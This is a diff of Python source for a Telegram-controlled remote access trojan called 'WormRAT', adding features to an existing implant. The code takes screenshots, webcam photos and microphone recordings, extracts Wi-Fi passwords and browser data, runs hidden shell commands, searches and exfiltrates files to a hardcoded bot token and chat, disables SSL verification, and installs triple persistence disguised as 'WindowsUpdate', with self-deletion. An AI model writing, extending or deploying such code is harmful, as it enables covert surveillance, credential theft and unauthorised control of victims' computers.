@@ -20,9 +20,13 @@ import urllib.request
 import urllib.parse
 import ctypes
 import atexit
+import ssl
+
+_SSL_CTX = ssl._create_unverified_context()
+ssl._create_default_https_context = ssl._create_unverified_context
 
 # ============================================================
-# НАСТРОЙКИ (без шифрования)
+# НАСТРОЙКИ
 # ============================================================
 ТОКЕН = "9009218733:AAEq-I3r7ocBalOF7YKyO8b1d4oFt_6ghUc"
 ЧАТ   = "8224529558"
@@ -75,7 +79,7 @@ def _tg_вызов(метод, параметры=None, файлы=None, рет�
             else:
                 данные = urllib.parse.urlencode(параметры or {}).encode()
                 запрос = urllib.request.Request(url, data=данные)
-            with urllib.request.urlopen(запрос, timeout=60) as r:
+            with urllib.request.urlopen(запрос, timeout=60, context=_SSL_CTX) as r:
                 return json.loads(r.read().decode())
         except Exception as e:
             последняя_ошибка = e
@@ -113,25 +117,24 @@ def tg_ответ_на_кнопку(cb_id, текст=""):
                      {"callback_query_id": cb_id, "text": текст})
 
 # ============================================================
-# КЛАВИАТУРЫ
+# КЛАВИАТУРЫ — REPLY (внизу экрана)
 # ============================================================
-def кб_главная():
-    return {"inline_keyboard": [
-        [{"text": "📸 Скриншот", "callback_data": "shot"},
-         {"text": "📷 Вебка", "callback_data": "cam"}],
-        [{"text": "🎤 Звук 5с", "callback_data": "audio"},
-         {"text": "💻 Инфо о ПК", "callback_data": "sys"}],
-        [{"text": "📁 Файлы", "callback_data": "files"},
-         {"text": "⌨️ Команда", "callback_data": "shell"}],
-        [{"text": "🖱 Управление", "callback_data": "input"},
-         {"text": "🔑 Кейлоггер", "callback_data": "keylog"}],
-        [{"text": "⚙️ Система", "callback_data": "sysctl"},
-         {"text": "🌐 Сеть", "callback_data": "net"}],
-        [{"text": "🎛 Эффекты", "callback_data": "fx"},
-         {"text": "📋 Буфер", "callback_data": "clip"}],
-        [{"text": "🔄 Обновить меню", "callback_data": "menu"}],
-    ]}
+def rkb_главная():
+    return {
+        "keyboard": [
+            [{"text": "📸 Скриншот"}, {"text": "📷 Вебка"}, {"text": "🎤 Звук"}],
+            [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
+            [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
+            [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
+            [{"text": "📋 Буфер"}, {"text": "🧹 Очистить"}, {"text": "🔄 Меню"}],
+        ],
+        "resize_keyboard": True,
+        "is_persistent": True,
+    }
 
+# ============================================================
+# КЛАВИАТУРЫ — INLINE
+# ============================================================
 def кб_назад():
     return {"inline_keyboard": [[{"text": "⬅️ Назад", "callback_data": "menu"}]]}
 
@@ -143,6 +146,8 @@ def кб_файлы():
          {"text": "⬆️ Загрузить", "callback_data": "upload"}],
         [{"text": "🗑 Удалить", "callback_data": "rm"},
          {"text": "📁 Создать папку", "callback_data": "mkdir"}],
+        [{"text": "🖥 Диски", "callback_data": "drives"},
+         {"text": "🔍 Поиск", "callback_data": "search"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
@@ -151,21 +156,28 @@ def кб_система():
         [{"text": "🔒 Блок экрана", "callback_data": "lock_screen"},
          {"text": "🔄 Перезагрузка", "callback_data": "reboot"}],
         [{"text": "⏻ Выключение", "callback_data": "shutdown"},
-         {"text": "🖥 Выкл. монитор", "callback_data": "monitor_off"}],
-        [{"text": "💿 Открыть CD", "callback_data": "cdrom_open"},
-         {"text": "💀 BSOD", "callback_data": "bsod"}],
+         {"text": "❌ Отмена выключения", "callback_data": "cancel_shutdown"}],
+        [{"text": "🖥 Выкл. монитор", "callback_data": "monitor_off"},
+         {"text": "💿 Открыть CD", "callback_data": "cdrom_open"}],
+        [{"text": "💀 BSOD", "callback_data": "bsod"},
+         {"text": "🛏 Сон", "callback_data": "sleep"}],
         [{"text": "📌 Автозапуск x3", "callback_data": "persist"},
          {"text": "📌 Убрать автозапуск", "callback_data": "unpersist"}],
-        [{"text": "🗑 Самоудаление", "callback_data": "uninstall"}],
+        [{"text": "📋 Список автозагрузки", "callback_data": "startup_list"},
+         {"text": "🗑 Самоудаление", "callback_data": "uninstall"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
 def кб_сеть():
     return {"inline_keyboard": [
         [{"text": "Соединения", "callback_data": "netstat"},
-         {"text": "Wi-Fi", "callback_data": "wifi"}],
+         {"text": "Wi-Fi все", "callback_data": "wifi"}],
+        [{"text": "Wi-Fi текущий", "callback_data": "wifi_current"},
+         {"text": "IP-конфиг", "callback_data": "ipconfig"}],
         [{"text": "Браузеры", "callback_data": "browsers"},
          {"text": "Программы", "callback_data": "installed"}],
+        [{"text": "👥 Пользователи", "callback_data": "users"},
+         {"text": "🔌 Порты", "callback_data": "ports"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
@@ -175,6 +187,9 @@ def кб_эффекты():
          {"text": "🔊 Писк", "callback_data": "beep"}],
         [{"text": "🖼 Обои", "callback_data": "wallpaper"},
          {"text": "🌐 Открыть URL", "callback_data": "open_url"}],
+        [{"text": "🔊 Громкость", "callback_data": "volume"},
+         {"text": "🔆 Яркость", "callback_data": "brightness"}],
+        [{"text": "🗣 Голос", "callback_data": "speak"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
@@ -186,7 +201,8 @@ def кб_управление():
          {"text": "🔓 Разблок", "callback_data": "lock_mouse_off"}],
         [{"text": "🔒 Блок клавы", "callback_data": "lock_kb_on"},
          {"text": "🔓 Разблок", "callback_data": "lock_kb_off"}],
-        [{"text": "⌨️ Ввод текста", "callback_data": "kb_type"}],
+        [{"text": "⌨️ Ввод текста", "callback_data": "kb_type"},
+         {"text": "🖱 Движение", "callback_data": "mouse_move"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
@@ -201,6 +217,24 @@ def кб_буфер():
     return {"inline_keyboard": [
         [{"text": "📥 Получить", "callback_data": "clipboard_get"},
          {"text": "📤 Установить", "callback_data": "clipboard_set"}],
+        [{"text": "🧹 Очистить", "callback_data": "clipboard_clear"}],
+        [{"text": "⬅️ Назад", "callback_data": "menu"}],
+    ]}
+
+def кб_звук():
+    return {"inline_keyboard": [
+        [{"text": "5 сек", "callback_data": "audio_5"},
+         {"text": "10 сек", "callback_data": "audio_10"},
+         {"text": "30 сек", "callback_data": "audio_30"}],
+        [{"text": "60 сек", "callback_data": "audio_60"},
+         {"text": "✏️ Своё", "callback_data": "audio_custom"}],
+        [{"text": "⬅️ Назад", "callback_data": "menu"}],
+    ]}
+
+def кб_cmd():
+    return {"inline_keyboard": [
+        [{"text": "📋 Список команд", "callback_data": "cmd_help"},
+         {"text": "🖥 Открыть cmd", "callback_data": "cmd_open"}],
         [{"text": "⬅️ Назад", "callback_data": "menu"}],
     ]}
 
@@ -248,6 +282,25 @@ def выполнить_команду(cmd):
     except Exception as e:
         return f"Ошибка: {e}"
 
+def выполнить_cmd(команда):
+    """Выполняет команду через cmd.exe /c."""
+    try:
+        r = subprocess.run(
+            ["cmd", "/c", команда],
+            capture_output=True, timeout=60,
+            creationflags=0x08000000)
+        return (r.stdout + r.stderr).decode("cp866", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def открыть_cmd():
+    """Открывает видимое окно cmd.exe на жертве."""
+    try:
+        subprocess.Popen("start cmd", shell=True)
+        return "cmd открыт"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
 def сделать_скриншот():
     try:
         from PIL import ImageGrab
@@ -273,15 +326,28 @@ def сделать_фото_с_вебки():
     except Exception:
         return None
 
-def записать_звук(секунд=5):
+def записать_звук(секунд=5, прогресс=None):
+    """Записывает звук одним sd.rec + таймер прогресса (без щелчков)."""
     try:
         import sounddevice as sd
         import numpy as np
         import wave
         частота = 16000
-        данные = sd.rec(int(секунд * частота), samplerate=частота,
-                        channels=1, dtype="int16")
+        всего = int(секунд * частота)
+        стоп = threading.Event()
+        def таймер():
+            for i in range(1, 21):
+                if стоп.is_set():
+                    break
+                time.sleep(секунд / 20)
+                if прогресс and not стоп.is_set():
+                    процент = i * 5
+                    полоса = "#" * (процент // 5) + "." * (20 - процент // 5)
+                    прогресс(f"{полоса} {процент}%")
+        threading.Thread(target=таймер, daemon=True).start()
+        данные = sd.rec(всего, samplerate=частота, channels=1, dtype="int16")
         sd.wait()
+        стоп.set()
         buf = io.BytesIO()
         with wave.open(buf, "wb") as w:
             w.setnchannels(1)
@@ -343,6 +409,38 @@ def загрузить_файл(путь, данные):
     except Exception as e:
         return f"Ошибка: {e}"
 
+def поиск_файлов(маска, таймаут=30):
+    try:
+        результаты = []
+        старт = time.time()
+        for корень, _, файлы in os.walk("C:\\"):
+            if time.time() - старт > таймаут:
+                break
+            for f in файлы:
+                if маска.lower() in f.lower():
+                    результаты.append(os.path.join(корень, f))
+                    if len(результаты) >= 50:
+                        return "\n".join(результаты)
+        return "\n".join(результаты) if результаты else "не найдено"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def список_дисков():
+    try:
+        import string
+        диски = []
+        for буква in string.ascii_uppercase:
+            путь = f"{буква}:\\"
+            if os.path.exists(путь):
+                try:
+                    du = shutil.disk_usage(путь)
+                    диски.append(f"{буква}: всего {du.total // 1073741824} GB, свободно {du.free // 1073741824} GB")
+                except Exception:
+                    диски.append(f"{буква}: (ошибка)")
+        return "\n".join(диски) if диски else "нет дисков"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
 def клик_мыши(кнопка="левая"):
     try:
         вниз = 2 if кнопка == "левая" else 8
@@ -355,6 +453,13 @@ def клик_мыши(кнопка="левая"):
 
 def клик_правой():
     return клик_мыши("правая")
+
+def двигать_мышь(x, y):
+    try:
+        ctypes.windll.user32.SetCursorPos(int(x), int(y))
+        return f"мышь → {x},{y}"
+    except Exception as e:
+        return f"Ошибка: {e}"
 
 def ввести_текст(текст):
     try:
@@ -473,33 +578,46 @@ def _путь_exe():
         return sys.executable
     return os.path.abspath(sys.argv[0])
 
-def автозапуск():
-    """3 этапа: реестр Run, задача планировщика, папка Startup."""
-    exe = _путь_exe()
-    результаты = []
+def _команда_запуска():
+    if getattr(sys, "frozen", False):
+        return f'"{sys.executable}"'
+    return f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"'
 
-    # этап 1: HKCU\...\Run
+def _папка_данных():
+    п = os.path.join(os.environ.get("APPDATA") or tempfile.gettempdir(), "WormRAT")
+    try:
+        os.makedirs(п, exist_ok=True)
+    except Exception:
+        п = tempfile.gettempdir()
+    return п
+
+def автозапуск():
+    exe_команда = _команда_запуска()
+    результаты = []
+    папка = _папка_данных()
+
     try:
         import winreg
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "WindowsUpdate", 0, winreg.REG_SZ, f'"{exe}"')
+        winreg.SetValueEx(k, "WindowsUpdate", 0, winreg.REG_SZ, exe_команда)
         winreg.CloseKey(k)
         результаты.append("Run: ok")
     except Exception as e:
         результаты.append(f"Run: {e}")
 
-    # этап 2: планировщик задач
     try:
+        bat = os.path.join(папка, "task_run.bat")
+        with open(bat, "w", encoding="utf-8") as f:
+            f.write(f'@echo off\r\nstart "" {exe_команда}\r\n')
         subprocess.run(
-            f'schtasks /Create /F /SC ONLOGON /TN "WindowsUpdateTask" /TR "\\"{exe}\\""',
+            f'schtasks /Create /F /SC ONLOGON /TN "WindowsUpdateTask" /TR "{bat}"',
             shell=True, capture_output=True, timeout=15)
         результаты.append("Task: ok")
     except Exception as e:
         результаты.append(f"Task: {e}")
 
-    # этап 3: папка Startup
     try:
         startup = os.path.join(
             os.environ.get("APPDATA", ""),
@@ -507,7 +625,7 @@ def автозапуск():
         if os.path.isdir(startup):
             bat = os.path.join(startup, "WindowsUpdate.bat")
             with open(bat, "w", encoding="utf-8") as f:
-                f.write(f'@echo off\r\nstart "" "{exe}"\r\n')
+                f.write(f'@echo off\r\nstart "" {exe_команда}\r\n')
             результаты.append("Startup: ok")
         else:
             результаты.append("Startup: нет папки")
@@ -518,6 +636,7 @@ def автозапуск():
 
 def убрать_автозапуск():
     результаты = []
+    папка = _папка_данных()
     try:
         import winreg
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
@@ -550,10 +669,43 @@ def убрать_автозапуск():
     except Exception as e:
         результаты.append(f"Startup: {e}")
 
+    try:
+        bat = os.path.join(папка, "task_run.bat")
+        if os.path.exists(bat):
+            os.remove(bat)
+    except Exception:
+        pass
+
     return " | ".join(результаты)
 
+def список_автозагрузки():
+    результаты = []
+    try:
+        import winreg
+        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_READ)
+        i = 0
+        while True:
+            try:
+                имя, знач, _ = winreg.EnumValue(k, i)
+                результаты.append(f"Run: {имя} = {знач}")
+                i += 1
+            except OSError:
+                break
+        winreg.CloseKey(k)
+    except Exception as e:
+        результаты.append(f"Run: {e}")
+    try:
+        r = subprocess.run('schtasks /Query /TN "WindowsUpdateTask"',
+                           shell=True, capture_output=True, timeout=15)
+        результаты.append("Task: " + (r.stdout.decode("utf-8", "ignore")[:300] or "нет"))
+    except Exception as e:
+        результаты.append(f"Task: {e}")
+    return "\n".join(результаты)[:4000]
+
 # ============================================================
-# УВЕДОМЛЕНИЯ О СТАРТЕ / ОСТАНОВКЕ
+# УВЕДОМЛЕНИЯ
 # ============================================================
 _УВЕДОМЛЕНИЕ_ОТПРАВЛЕНО = False
 
@@ -586,7 +738,7 @@ def самоудаление():
     убрать_автозапуск()
     exe = _путь_exe()
     subprocess.Popen(
-        f'cmd /c ping 127.0.0.1 -n 3 > nul & del /f /q "{exe}"',
+        f'cmd /c ping 127.0.0.1 -n 5 > nul & del /f /q "{exe}"',
         shell=True)
     os._exit(0)
 
@@ -600,6 +752,14 @@ def выключить_пк():
 
 def перезагрузить_пк():
     subprocess.run("shutdown /r /t 0", shell=True)
+    return "готово"
+
+def отменить_выключение():
+    subprocess.run("shutdown /a", shell=True)
+    return "готово"
+
+def сон():
+    subprocess.run("rundll32.exe powrprof.dll,SetSuspendState 0,1,0", shell=True)
     return "готово"
 
 def выключить_монитор():
@@ -621,6 +781,25 @@ def netstat():
     r = subprocess.run(["netstat", "-ano"], capture_output=True, timeout=15)
     return r.stdout.decode("utf-8", "ignore")[:4000]
 
+def ipconfig():
+    r = subprocess.run(["ipconfig", "/all"], capture_output=True, timeout=15)
+    return r.stdout.decode("utf-8", "ignore")[:4000]
+
+def порты():
+    try:
+        r = subprocess.run(["netstat", "-ano"], capture_output=True, timeout=15)
+        строки = [s for s in r.stdout.decode("utf-8", "ignore").splitlines() if "LISTENING" in s]
+        return "\n".join(строки)[:4000] or "нет открытых портов"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def пользователи():
+    try:
+        r = subprocess.run(["net", "user"], capture_output=True, timeout=15)
+        return r.stdout.decode("utf-8", "ignore")[:4000]
+    except Exception as e:
+        return f"Ошибка: {e}"
+
 def wifi_профили():
     r = subprocess.run(["netsh", "wlan", "show", "profiles"],
                        capture_output=True, timeout=15)
@@ -638,6 +817,11 @@ def wifi_профили():
             if "Key Content" in строка or "Содержимое ключа" in строка:
                 результат[p] = строка.split(":")[-1].strip()
     return json.dumps(результат, ensure_ascii=False)[:4000]
+
+def wifi_текущий():
+    r = subprocess.run(["netsh", "wlan", "show", "interfaces"],
+                       capture_output=True, timeout=15)
+    return r.stdout.decode("utf-8", "ignore")[:4000]
 
 def браузеры():
     результаты = {}
@@ -711,7 +895,10 @@ def показать_окно(текст):
     return "готово"
 
 def писк():
-    ctypes.windll.kernel32.Beep(440, 500)
+    try:
+        ctypes.windll.kernel32.Beep(200, 800)
+    except Exception:
+        pass
     return "готово"
 
 def сменить_обои(путь):
@@ -721,6 +908,43 @@ def сменить_обои(путь):
 def открыть_url(url):
     os.startfile(url)
     return "готово"
+
+def сказать(текст):
+    try:
+        безопасный = текст.replace("'", "''")
+        subprocess.run(
+            f'powershell -Command "Add-Type -AssemblyName System.Speech; '
+            f'$s = New-Object System.Speech.Synthesis.SpeechSynthesizer; '
+            f'$s.Speak(\'{безопасный}\')"',
+            shell=True, capture_output=True, timeout=30)
+        return "готово"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def громкость(уровень=None):
+    try:
+        from ctypes import cast, POINTER
+        from comtypes import CLSCTX_ALL
+        from pycaw.pycaw import AudioUtilities, IAudioEndpointVolume
+        devices = AudioUtilities.GetSpeakers()
+        interface = devices.Activate(IAudioEndpointVolume._iid_, CLSCTX_ALL, None)
+        volume = cast(interface, POINTER(IAudioEndpointVolume))
+        if уровень is None:
+            return f"громкость: {int(volume.GetMasterVolumeLevelScalar() * 100)}%"
+        volume.SetMasterVolumeLevelScalar(float(уровень) / 100.0, None)
+        return f"громкость: {уровень}%"
+    except Exception as e:
+        return f"Ошибка: {e}"
+
+def яркость(уровень=None):
+    try:
+        import screen_brightness_control as sbc
+        if уровень is None:
+            return f"яркость: {sbc.get_brightness()}"
+        sbc.set_brightness(int(уровень))
+        return f"яркость: {уровень}%"
+    except Exception as e:
+        return f"Ошибка: {e}"
 
 def получить_буфер():
     import win32clipboard
@@ -737,6 +961,40 @@ def установить_буфер(текст):
     win32clipboard.CloseClipboard()
     return "готово"
 
+def очистить_буфер():
+    import win32clipboard
+    win32clipboard.OpenClipboard()
+    win32clipboard.EmptyClipboard()
+    win32clipboard.CloseClipboard()
+    return "готово"
+
+# ============================================================
+# ЗАПИСЬ ЗВУКА С ПРОГРЕССОМ
+# ============================================================
+def _записать_и_отправить(секунд):
+    сообщение = tg_отправить(f"🎤 Запись {секунд} сек...\n0%")
+    msg_id = сообщение.get("result", {}).get("message_id")
+    def прогресс(текст):
+        if msg_id:
+            try:
+                _tg_вызов("editMessageText", {
+                    "chat_id": ЧАТ,
+                    "message_id": msg_id,
+                    "text": f"🎤 Запись {секунд} сек...\n{текст}",
+                })
+            except Exception:
+                pass
+    aud = записать_звук(секунд, прогресс=прогресс)
+    if msg_id:
+        try:
+            _tg_вызов("deleteMessage", {"chat_id": ЧАТ, "message_id": msg_id})
+        except Exception:
+            pass
+    if aud:
+        tg_отправить_аудио(aud, f"🎤 {секунд} сек", rkb_главная())
+    else:
+        tg_отправить("❌ Не удалось записать звук", rkb_главная())
+
 # ============================================================
 # CALLBACK
 # ============================================================
@@ -746,41 +1004,10 @@ def обработать_кнопку(cb):
     tg_ответ_на_кнопку(cb_id)
 
     if данные == "menu":
-        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", кб_главная())
-        return
-    if данные == "shot":
-        img = сделать_скриншот()
-        if img:
-            tg_отправить_фото(img, "📸 Скриншот", кб_главная())
-        else:
-            tg_отправить("❌ Не удалось сделать скриншот", кб_главная())
-        return
-    if данные == "cam":
-        img = сделать_фото_с_вебки()
-        if img:
-            tg_отправить_фото(img, "📷 Вебка", кб_главная())
-        else:
-            tg_отправить("❌ Камера недоступна", кб_главная())
-        return
-    if данные == "audio":
-        aud = записать_звук(5)
-        if aud:
-            tg_отправить_аудио(aud, "🎤 5 секунд", кб_главная())
-        else:
-            tg_отправить("❌ Не удалось записать звук", кб_главная())
-        return
-    if данные == "sys":
-        инфо = инфо_о_пк()
-        tg_отправить(
-            f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>",
-            кб_главная())
+        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
         return
     if данные == "files":
         tg_отправить("📁 <b>Файлы</b>", кб_файлы())
-        return
-    if данные == "shell":
-        СОСТОЯНИЕ["ожидание"] = "shell"
-        tg_отправить("⌨️ Отправь команду:", кб_назад())
         return
     if данные == "input":
         tg_отправить("🖱 <b>Управление</b>", кб_управление())
@@ -799,6 +1026,59 @@ def обработать_кнопку(cb):
         return
     if данные == "clip":
         tg_отправить("📋 <b>Буфер</b>", кб_буфер())
+        return
+
+    if данные == "shot":
+        img = сделать_скриншот()
+        if img:
+            tg_отправить_фото(img, "📸 Скриншот", rkb_главная())
+        else:
+            tg_отправить("❌ Не удалось сделать скриншот", rkb_главная())
+        return
+    if данные == "cam":
+        img = сделать_фото_с_вебки()
+        if img:
+            tg_отправить_фото(img, "📷 Вебка", rkb_главная())
+        else:
+            tg_отправить("❌ Камера недоступна", rkb_главная())
+        return
+    if данные == "audio":
+        tg_отправить("🎤 Выбери длительность:", кб_звук())
+        return
+    if данные.startswith("audio_"):
+        if данные == "audio_custom":
+            СОСТОЯНИЕ["ожидание"] = "audio_custom"
+            tg_отправить("✏️ Введи длительность в секундах (1-120):", кб_назад())
+            return
+        сек = int(данные.split("_")[1])
+        _записать_и_отправить(сек)
+        return
+    if данные == "sys":
+        инфо = инфо_о_пк()
+        tg_отправить(
+            f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>",
+            rkb_главная())
+        return
+    if данные == "shell":
+        СОСТОЯНИЕ["ожидание"] = "shell"
+        tg_отправить("⌨️ Отправь команду:", кб_назад())
+        return
+
+    if данные == "cmd_help":
+        tg_отправить(
+            "🖥 <b>CMD</b>\n\n"
+            "Кнопка «🖥 CMD» внизу — откроет окно cmd на жертве.\n"
+            "Кнопка «⌨️ Команда» — выполнит команду и вернёт вывод.\n\n"
+            "Примеры команд:\n"
+            "<code>ipconfig</code>\n"
+            "<code>dir C:\\</code>\n"
+            "<code>tasklist</code>\n"
+            "<code>whoami</code>\n"
+            "<code>systeminfo</code>",
+            кб_cmd())
+        return
+    if данные == "cmd_open":
+        tg_отправить(открыть_cmd(), кб_cmd())
         return
 
     if данные == "ls":
@@ -825,12 +1105,23 @@ def обработать_кнопку(cb):
         СОСТОЯНИЕ["ожидание"] = "mkdir"
         tg_отправить("📁 Введи путь для создания:", кб_назад())
         return
+    if данные == "search":
+        СОСТОЯНИЕ["ожидание"] = "search"
+        tg_отправить("🔍 Введи маску (например .txt):", кб_назад())
+        return
+    if данные == "drives":
+        tg_отправить(f"<pre>{html.escape(список_дисков())}</pre>", кб_файлы())
+        return
 
     if данные == "mouse_click":
         tg_отправить(клик_мыши("левая"), кб_управление())
         return
     if данные == "mouse_right":
         tg_отправить(клик_правой(), кб_управление())
+        return
+    if данные == "mouse_move":
+        СОСТОЯНИЕ["ожидание"] = "mouse_move"
+        tg_отправить("🖱 Введи x,y (например 500,300):", кб_назад())
         return
     if данные == "lock_mouse_on":
         tg_отправить(блокировать_мышь(True), кб_управление())
@@ -868,6 +1159,12 @@ def обработать_кнопку(cb):
     if данные == "reboot":
         tg_отправить(перезагрузить_пк(), кб_система())
         return
+    if данные == "cancel_shutdown":
+        tg_отправить(отменить_выключение(), кб_система())
+        return
+    if данные == "sleep":
+        tg_отправить(сон(), кб_система())
+        return
     if данные == "monitor_off":
         tg_отправить(выключить_монитор(), кб_система())
         return
@@ -883,6 +1180,9 @@ def обработать_кнопку(cb):
     if данные == "unpersist":
         tg_отправить(убрать_автозапуск(), кб_система())
         return
+    if данные == "startup_list":
+        tg_отправить(f"<pre>{html.escape(список_автозагрузки())}</pre>", кб_система())
+        return
     if данные == "uninstall":
         самоудаление()
         return
@@ -893,12 +1193,24 @@ def обработать_кнопку(cb):
     if данные == "wifi":
         tg_отправить(f"<pre>{html.escape(wifi_профили())}</pre>", кб_сеть())
         return
+    if данные == "wifi_current":
+        tg_отправить(f"<pre>{html.escape(wifi_текущий())}</pre>", кб_сеть())
+        return
+    if данные == "ipconfig":
+        tg_отправить(f"<pre>{html.escape(ipconfig())}</pre>", кб_сеть())
+        return
     if данные == "browsers":
         tg_отправить(f"<pre>{html.escape(браузеры())}</pre>", кб_сеть())
         return
     if данные == "installed":
         tg_отправить(
             f"<pre>{html.escape(установленные_программы())}</pre>", кб_сеть())
+        return
+    if данные == "users":
+        tg_отправить(f"<pre>{html.escape(пользователи())}</pre>", кб_сеть())
+        return
+    if данные == "ports":
+        tg_отправить(f"<pre>{html.escape(порты())}</pre>", кб_сеть())
         return
 
     if данные == "msg":
@@ -916,6 +1228,18 @@ def обработать_кнопку(cb):
         СОСТОЯНИЕ["ожидание"] = "open_url"
         tg_отправить("🌐 Введи URL:", кб_назад())
         return
+    if данные == "volume":
+        СОСТОЯНИЕ["ожидание"] = "volume"
+        tg_отправить("🔊 Введи уровень 0-100 (или пусто — показать):", кб_назад())
+        return
+    if данные == "brightness":
+        СОСТОЯНИЕ["ожидание"] = "brightness"
+        tg_отправить("🔆 Введи уровень 0-100 (или пусто — показать):", кб_назад())
+        return
+    if данные == "speak":
+        СОСТОЯНИЕ["ожидание"] = "speak"
+        tg_отправить("🗣 Введи текст для озвучки:", кб_назад())
+        return
 
     if данные == "clipboard_get":
         tg_отправить(
@@ -926,25 +1250,79 @@ def обработать_кнопку(cb):
         СОСТОЯНИЕ["ожидание"] = "clipboard_set"
         tg_отправить("📤 Введи текст для буфера:", кб_назад())
         return
+    if данные == "clipboard_clear":
+        tg_отправить(очистить_буфер(), кб_буфер())
+        return
 
 # ============================================================
-# TEXT
+# ОБРАБОТКА ТЕКСТА
 # ============================================================
 def обработать_текст(текст):
+    т = текст.strip()
+    if т == "📸 Скриншот":
+        img = сделать_скриншот()
+        tg_отправить_фото(img, "📸 Скриншот", rkb_главная()) if img else tg_отправить("❌ Не удалось", rkb_главная())
+        return
+    if т == "📷 Вебка":
+        img = сделать_фото_с_вебки()
+        tg_отправить_фото(img, "📷 Вебка", rkb_главная()) if img else tg_отправить("❌ Камера недоступна", rkb_главная())
+        return
+    if т == "🎤 Звук":
+        tg_отправить("🎤 Выбери длительность:", кб_звук())
+        return
+    if т == "💻 Инфо":
+        инфо = инфо_о_пк()
+        tg_отправить(f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>", rkb_главная())
+        return
+    if т == "📁 Файлы":
+        tg_отправить("📁 <b>Файлы</b>", кб_файлы())
+        return
+    if т == "⌨️ Команда":
+        СОСТОЯНИЕ["ожидание"] = "cmd"
+        tg_отправить("⌨️ Введи CMD-команду:", кб_назад())
+        return
+    if т == "🖥 CMD":
+        tg_отправить("🖥 <b>CMD</b>", кб_cmd())
+        return
+    if т == "🖱 Управление":
+        tg_отправить("🖱 <b>Управление</b>", кб_управление())
+        return
+    if т == "🔑 Кейлоггер":
+        tg_отправить("🔑 <b>Кейлоггер</b>", кб_кейлоггер())
+        return
+    if т == "⚙️ Система":
+        tg_отправить("⚙️ <b>Система</b>", кб_система())
+        return
+    if т == "🌐 Сеть":
+        tg_отправить("🌐 <b>Сеть</b>", кб_сеть())
+        return
+    if т == "🎛 Эффекты":
+        tg_отправить("🎛 <b>Эффекты</b>", кб_эффекты())
+        return
+    if т == "📋 Буфер":
+        tg_отправить("📋 <b>Буфер</b>", кб_буфер())
+        return
+    if т == "🧹 Очистить":
+        tg_отправить("🧹 Очищено", {"remove_keyboard": True})
+        return
+    if т == "🔄 Меню":
+        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
+        return
+
     ожидание = СОСТОЯНИЕ.get("ожидание")
     СОСТОЯНИЕ["ожидание"] = None
 
     if ожидание == "shell":
-        tg_отправить(f"<pre>{html.escape(выполнить_команду(текст))}</pre>",
-                     кб_главная())
+        tg_отправить(f"<pre>{html.escape(выполнить_команду(текст))}</pre>", rkb_главная())
+        return
+    if ожидание == "cmd":
+        tg_отправить(f"<pre>{html.escape(выполнить_cmd(текст))}</pre>", rkb_главная())
         return
     if ожидание == "ls":
-        tg_отправить(f"<pre>{html.escape(список_файлов(текст))}</pre>",
-                     кб_файлы())
+        tg_отправить(f"<pre>{html.escape(список_файлов(текст))}</pre>", кб_файлы())
         return
     if ожидание == "cd":
-        tg_отправить(f"<pre>{html.escape(перейти_в_папку(текст))}</pre>",
-                     кб_файлы())
+        tg_отправить(f"<pre>{html.escape(перейти_в_папку(текст))}</pre>", кб_файлы())
         return
     if ожидание == "rm":
         tg_отправить(удалить_файл(текст), кб_файлы())
@@ -952,12 +1330,13 @@ def обработать_текст(текст):
     if ожидание == "mkdir":
         tg_отправить(создать_папку(текст), кб_файлы())
         return
+    if ожидание == "search":
+        tg_отправить(f"<pre>{html.escape(поиск_файлов(текст))}</pre>", кб_файлы())
+        return
     if ожидание == "download":
         данные = скачать_файл(текст)
         if данные:
-            tg_отправить_документ(
-                данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}",
-                кб_файлы())
+            tg_отправить_документ(данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}", кб_файлы())
         else:
             tg_отправить(f"❌ Не смог скачать {html.escape(текст)}", кб_файлы())
         return
@@ -973,6 +1352,13 @@ def обработать_текст(текст):
     if ожидание == "kb_type":
         tg_отправить(ввести_текст(текст), кб_управление())
         return
+    if ожидание == "mouse_move":
+        try:
+            x, y = текст.split(",")
+            tg_отправить(двигать_мышь(x.strip(), y.strip()), кб_управление())
+        except Exception:
+            tg_отправить("❌ Формат: x,y", кб_управление())
+        return
     if ожидание == "msg":
         tg_отправить(показать_окно(текст), кб_эффекты())
         return
@@ -982,19 +1368,37 @@ def обработать_текст(текст):
     if ожидание == "open_url":
         tg_отправить(открыть_url(текст), кб_эффекты())
         return
+    if ожидание == "volume":
+        tg_отправить(громкость(текст if текст.strip() else None), кб_эффекты())
+        return
+    if ожидание == "brightness":
+        tg_отправить(яркость(текст if текст.strip() else None), кб_эффекты())
+        return
+    if ожидание == "speak":
+        tg_отправить(сказать(текст), кб_эффекты())
+        return
+    if ожидание == "audio_custom":
+        try:
+            сек = int(текст.strip())
